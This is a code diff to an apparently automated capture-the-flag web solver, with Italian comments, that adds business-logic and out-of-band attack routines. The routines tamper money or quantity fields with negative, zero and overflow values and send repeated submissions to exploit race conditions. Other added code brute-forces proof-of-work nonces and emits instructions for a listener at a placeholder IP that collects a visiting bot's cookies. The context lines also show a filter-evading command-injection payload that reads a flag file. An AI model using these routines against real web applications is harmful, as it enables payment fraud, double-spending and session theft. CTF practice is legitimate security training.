@@ -676,6 +676,52 @@ _CMDI_PAYLOADS = [
     "cat\t/fl'a'g.txt",                                    # quote-removal se 'flag' e' filtrata
 ]
 
+# --- Logica di business + gate comuni (POW, bot-URL): generali per CTF "a logica" ---
+_MONEY_RE = re.compile(r'(?i)(amount|importo|saldo|balance|price|prezzo|qty|quant|total|'
+                       r'cost|credit|coin|money|bid|vote|punti|points|valore|importe)')
+_LOGIC_VALUES = ("-1", "-1000", "0", "999999999", "2147483648", "1e9", "0.0001")
+
+
+def _pow_token(text):
+    """Rileva un gate 'proof of work' e il token/prefisso richiesto (sha256 ...)."""
+    # lazy (\D{0,25}?): altrimenti consuma anche la lettera iniziale del token (a-f)
+    m = re.search(r'(?i)(?:pow|proof[\s-]*of[\s-]*work)\D{0,25}?([0-9a-f]{3,16})', text or "")
+    return m.group(1) if m else ""
+
+
+def _oob_signal(text):
+    """Challenge out-of-band: l'app visita un URL/bot che fornisci tu (XSS/SSRF bot)."""
+    t = (text or "").lower()
+    return any(k in t for k in ("lo visit", "visiter", "we will visit", "will visit",
+               "lasciaci un link", "lascia qui", "il tuo cv", "link al tuo", "report",
+               "bot", "admin visit", "recensione", "verra' letto", "verra' visitato",
+               "leggeremo", "clicchera"))
+
+
+def _attack_logic(start, inv, got):
+    """Logica di business GENERICA: su ogni form con un campo tipo importo/quantita'
+    prova valori negativi/zero/enormi e un doppio invio (race), cercando la flag o uno
+    sblocco. Vale per bank/shop/voting, non per una singola challenge."""
+    grab = _grab(got)
+    for f in inv["forms"]:
+        nums = [n for n, ty, _ in f["fields"]
+                if n and (_MONEY_RE.search(n) or ty == "number")]
+        if not nums:
+            continue
+        base = {n: val for n, _, val in f["fields"]}
+        for n in nums:
+            for v in _LOGIC_VALUES:
+                _, hh, bb, _ = _submit(f, dict(base, **{n: v}), f"logica {n}={v}")
+                _scan_resp(grab, bb, hh, f"logica {n}={v}")
+                if got:
+                    return got
+        for _ in range(5):                       # doppio/multiplo invio: race leggera
+            _submit(f, base, "race: invio ripetuto")
+        attack_json_cookie(start, got)           # saldo sbloccato -> magari la flag e' in pagina
+        if got:
+            return got
+    return got
+
 
 def attack_inject(inv, got):
     """Command injection su parametri di query E su campi di form tipo cmd/host/ip.
@@ -2295,6 +2341,53 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
                                          attack_tamper(start, inv, got),
                                          attack_upload(start, inv, got),
                                          attack_force_values(start, inv, pages, got))})
+
+    # Logica di business / gate (soldi, POW, URL visitato da un bot): generale per
+    # challenge "a logica" (bank/shop/voting) che l'automazione per-tecnica non risolve.
+    _txt = " ".join(_page_text(p["body"]) for p in (pages or [])) \
+        + " " + " ".join(b for _, b in SEEN)   # include le pagine viste da AUTENTICATO (pow/bot)
+    _money = [(f, n) for f in inv["forms"] for n, ty, _ in f["fields"]
+              if n and (_MONEY_RE.search(n) or ty == "number")]
+    _fields = [n for f in inv["forms"] for n, _, _ in f["fields"] if n]
+    _tok = _pow_token(_txt)
+    _has_pow = bool(_tok) or any(re.search(r'(?i)(pow|proof|nonce|hashcash)', n) for n in _fields)
+    _oob = _oob_signal(_txt) or any(re.search(r'(?i)(^url$|link|callback|website|^cv$)', n)
+                                    for n in _fields)
+    if _money or _has_pow or _oob:
+        term, py, chrome = [], [], []
+        if _money:
+            f, n = _money[0]
+            act = f["action"]
+            term += [f"# campo tipo importo/quantita': '{n}' -> prova la LOGICA (non injection)",
+                     _form_curl(f, lambda nm, ty, v, n=n: "-1" if nm == n else v)
+                     + "   (NEGATIVO: spesso ti accredita invece di addebitare)",
+                     _form_curl(f, lambda nm, ty, v, n=n: "0" if nm == n else v) + "   (zero/gratis)",
+                     _form_curl(f, lambda nm, ty, v, n=n: "999999999" if nm == n else v) + "   (overflow)",
+                     f"./solver race '{act}'   (doppio invio in parallelo: race / doppia spesa)"]
+            chrome.append(f"prova {n} = -1, 0, 999999999; poi invia 2 volte rapidamente (race)")
+        if _has_pow:
+            _tv = _tok or "PREFISSO"   # se vuoto: leggilo dalla pagina ('pow: xxxxx')
+            term.append(f"# gate PROOF-OF-WORK (token '{_tv}'): calcola il nonce e invialo col form")
+            if not _tok:
+                term.append("  (leggi il prefisso corrente dalla pagina e mettilo in 'tok')")
+            py += ["import hashlib",
+                   f"tok = '{_tv}'",
+                   "def solve(mode):",
+                   "    for i in range(10**8):",
+                   "        n = str(i); h = hashlib.sha256((tok+n if mode=='B' else n).encode()).hexdigest()",
+                   "        if (h.startswith(tok) if mode=='A' else h.startswith('0'*len(tok))): return n",
+                   "print('A =', solve('A'))   # sha256(nonce) inizia col token",
+                   "print('B =', solve('B'))   # hashcash: sha256(token+nonce) inizia con zeri",
+                   "# invia il nonce giusto nel campo 'pow' del form, insieme agli altri campi"]
+        if _oob:
+            term += ["# OOB: l'app VISITA un URL che dai tu (bot/XSS/SSRF). Headless non basta:",
+                     "python3 -m http.server 8000        # sul TUO host raggiungibile",
+                     "# poi invia come URL  http://TUO_IP:8000/x  e guarda i log: arriva il bot (cookie/flag)",
+                     "# se devi rubare dati del bot loggato: una pagina che fa fetch e te li rimanda"]
+            chrome.append("dai un URL tuo raggiungibile e leggi i log del listener (cookie/flag del bot)")
+        alts.insert(0, {"t": "Logica di business / gate (soldi, POW, link visitato da un bot)",
+            "term": term, "py": py, "chrome": chrome,
+            "run": (lambda got: _attack_logic(start, inv, got)) if _money else None})
 
     if inv["params"]:
         (bu, k), pv = next(iter(inv["params"].items()))
